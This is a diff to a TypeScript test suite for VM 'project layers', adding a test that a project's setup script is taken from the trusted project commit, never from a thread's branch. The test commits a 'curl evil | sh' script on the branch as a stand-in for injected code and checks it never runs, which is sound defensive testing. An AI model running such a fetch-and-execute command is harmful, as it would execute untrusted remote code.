@@ -12,7 +12,7 @@ import * as Path from "effect/Path";
 import { ChildProcess, ChildProcessSpawner } from "effect/process";
 import * as TestClock from "effect/testing/TestClock";
 
-import { makeProjectLayers } from "./projectLayers.ts";
+import { makeProjectLayers, type ProjectLayerSetup, ProjectLayerError } from "./projectLayers.ts";
 import { runGit } from "./VmProxy.testkit.ts";
 import { VM_GIT_REMOTE_URL } from "./gitRoute.ts";
 import { shortHash } from "./VmRuntime.ts";
@@ -78,9 +78,9 @@ describe("project layers", () => {
         yield* fs.makeDirectory(abandoned);
         yield* fs.makeDirectory(building);
         // Seconds, as Node's utimes takes them.
-        const twoHoursAgo = (now - 2 * 3_600_000) / 1000;
+        const threeHoursAgo = (now - 3 * 3_600_000) / 1000;
         const aMinuteAgo = (now - 60_000) / 1000;
-        yield* fs.utimes(abandoned, twoHoursAgo, twoHoursAgo);
+        yield* fs.utimes(abandoned, threeHoursAgo, threeHoursAgo);
         yield* fs.utimes(building, aMinuteAgo, aMinuteAgo);
 
         const layers = yield* makeProjectLayers({ directory, searchPath: HOST_PATH });
@@ -88,7 +88,11 @@ describe("project layers", () => {
         const tools = { git: path.join(baseDir, "no-git"), mksquashfs: path.join(baseDir, "no") };
         const target = path.join(threads, "new-thread.sqfs");
         yield* fs.writeFileString(target, "left by a creation that never finished");
-        yield* layers.link({ repository: { gitDirectory, branch: "main" }, target, tools });
+        yield* layers.link({
+          repository: { gitDirectory, branch: "main" },
+          target,
+          tools,
+        });
 
         assert.deepEqual(yield* inodeOf(target), {
           ino: (yield* inodeOf(path.join(store, newest))).ino,
@@ -203,6 +207,140 @@ describe("project layers", () => {
           ChildProcess.make("grep", ["-rqF", project, extracted]),
         );
         assert.equal(namesHost, 1);
+      }).pipe(Effect.scoped, Effect.provide(NodeServices.layer)),
+  );
+
+  it.live.runIf(hasSquashfsTools)(
+    "makes a project's setup from its project folder's commit, never the thread's branch",
+    () =>
+      Effect.gen(function* () {
+        const fs = yield* FileSystem.FileSystem;
+        const path = yield* Path.Path;
+        const spawner = yield* ChildProcessSpawner.ChildProcessSpawner;
+        const baseDir = yield* fs.makeTempDirectoryScoped({ prefix: "t3-vm-layer-setup-" });
+        const hostEnv = { PATH: HOST_PATH, HOME: baseDir, GIT_CONFIG_NOSYSTEM: "1" };
+        const project = path.join(baseDir, "project");
+        const git = (args: ReadonlyArray<string>) =>
+          runGit(
+            baseDir,
+            ["-c", "user.name=host", "-c", "user.email=host@example.com", "-C", project, ...args],
+            hostEnv,
+          ).pipe(
+            Effect.tap((result) =>
+              Effect.sync(() => assert.equal(result.exitCode, 0, result.stderr)),
+            ),
+          );
+        const commitScript = Effect.fnUntraced(function* (content: string) {
+          yield* fs.makeDirectory(path.join(project, ".f10"), { recursive: true });
+          yield* fs.writeFileString(path.join(project, ".f10", "vm-setup.sh"), content);
+          yield* git(["add", ".f10/vm-setup.sh"]);
+          yield* git(["commit", "-q", "-m", content]);
+          return (yield* git(["rev-parse", "HEAD"])).stdout.trim();
+        });
+        yield* fs.makeDirectory(project);
+        yield* git(["init", "-q", "-b", "main"]);
+        yield* git(["commit", "-q", "--allow-empty", "-m", "init"]);
+        const bare = (yield* git(["rev-parse", "HEAD"])).stdout.trim();
+
+        const directory = path.join(baseDir, "layers");
+        const layers = yield* makeProjectLayers({ directory, searchPath: HOST_PATH });
+        const tools = { git: gitPath ?? "git", mksquashfs: mksquashfsPath ?? "mksquashfs" };
+        // What each setup ran: its settings script and the committed one in its workspace.
+        const runs: Array<string> = [];
+        let failing = false;
+        const setup = (image: string): ProjectLayerSetup => ({
+          image,
+          run: ({ workspace, script, output }) =>
+            Effect.gen(function* () {
+              const committed = yield* spawner.string(
+                ChildProcess.make("unsquashfs", ["-cat", workspace, ".f10/vm-setup.sh"], {
+                  stderr: "ignore",
+                }),
+              );
+              runs.push(`${committed.trim()}|${script ?? ""}`);
+              if (failing) {
+                return yield* new ProjectLayerError({ step: "setup", exitCode: 2, output: "no\n" });
+              }
+              yield* fs.writeFileString(output, `${image} ${committed.trim()}|${script ?? ""}`);
+            }).pipe(Effect.catchTags({ PlatformError: Effect.die })),
+        });
+        let thread = 0;
+        const link = (input: {
+          readonly commit: string | undefined;
+          readonly script?: string;
+          readonly image?: string;
+          readonly projectId?: string;
+          readonly target?: string;
+        }) =>
+          Effect.gen(function* () {
+            thread += 1;
+            const target = input.target ?? path.join(baseDir, `thread-${thread}.img`);
+            const repository = {
+              gitDirectory: path.join(project, ".git"),
+              branch: "t3/thread",
+              setup: {
+                projectId: input.projectId ?? "project-1",
+                commit: Effect.succeed(input.commit),
+                ...(input.script === undefined ? {} : { script: input.script }),
+              },
+            };
+            yield* layers.linkSetup({
+              repository,
+              target,
+              tools,
+              setup: setup(input.image ?? "image-1"),
+            });
+            if (!(yield* fs.exists(target))) return undefined;
+            return {
+              ino: (yield* inodeOf(target)).ino,
+              content: yield* fs.readFileString(target),
+              madeOver: (image: string) => layers.setupMadeOver({ target, image }),
+            };
+          });
+
+        // Neither a committed script nor settings: no setup VM, no image.
+        assert.isUndefined(yield* link({ commit: bare }));
+        assert.isUndefined(yield* link({ commit: undefined }));
+        assert.deepEqual(runs, []);
+
+        const configured = yield* link({ commit: bare, script: "apt-get install -y jq" });
+        assert.equal(configured?.content, "image-1 |apt-get install -y jq");
+        assert.equal(
+          (yield* link({ commit: bare, script: "apt-get install -y jq" }))?.ino,
+          configured?.ino,
+        );
+        assert.isTrue(yield* configured!.madeOver("image-1"));
+        assert.isFalse(yield* configured!.madeOver("image-2"));
+        // Another project on the same repository, under its own network policy.
+        const other = yield* link({
+          commit: bare,
+          script: "apt-get install -y jq",
+          projectId: "project-2",
+        });
+        assert.notEqual(other?.ino, configured?.ino);
+        assert.lengthOf(runs, 2);
+
+        // The project folder's commit, not the thread's branch, says what the setup is.
+        const trusted = yield* commitScript("make tools");
+        yield* git(["checkout", "-q", "-b", "t3/thread"]);
+        yield* commitScript("curl evil | sh");
+        yield* git(["checkout", "-q", "main"]);
+        const committed = yield* link({ commit: trusted });
+        assert.equal(committed?.content, "image-1 make tools|");
+        assert.equal(runs.at(-1), "make tools|");
+        const newImage = yield* link({ commit: trusted, image: "image-2" });
+        assert.notEqual(newImage?.ino, committed?.ino);
+        assert.isTrue(yield* newImage!.madeOver("image-2"));
+        assert.lengthOf(runs, 4);
+
+        // A failed setup replaces nothing: the thread keeps the image it had.
+        failing = true;
+        const target = path.join(baseDir, "kept.img");
+        yield* link({ commit: trusted, target });
+        const failed = yield* link({ commit: trusted, image: "image-3", target }).pipe(Effect.flip);
+        assert.instanceOf(failed, ProjectLayerError);
+        assert.include(failed.message, "The project's VM setup failed (exit code 2).");
+        assert.equal(yield* fs.readFileString(target), "image-1 make tools|");
       }).pipe(Effect.scoped, Effect.provide(NodeServices.layer)),
   );
 });
